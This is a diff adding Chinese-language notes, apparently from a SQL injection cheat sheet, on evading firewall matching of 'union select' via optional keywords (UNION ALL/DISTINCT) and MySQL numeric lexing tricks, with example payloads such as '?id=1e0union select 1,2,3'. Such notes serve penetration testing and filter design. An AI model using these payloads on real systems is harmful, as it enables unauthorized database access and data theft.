@@ -333,6 +333,29 @@ UNION(SELECT(1),2,3)
 ```
 
 
+- **插入可选合法关键字**：打断对连续 `union select` 的精确匹配：
+例：
+```
+UNION ALL SELECT 1,2,3
+UNION DISTINCT SELECT 1,2,3
+```
+
+
+
+- **数字词法边界（常见于 MySQL）**：利用浮点数或科学计数法在字母处自动结束数字 token 的特性，使前面不出现空格也能切分出关键字：
+
+例：
+```
+?id=1e0union select 1,2,3
+?id=1.1union select 1,2,3
+```
+
+
+
+
+
+
+
 
 
 
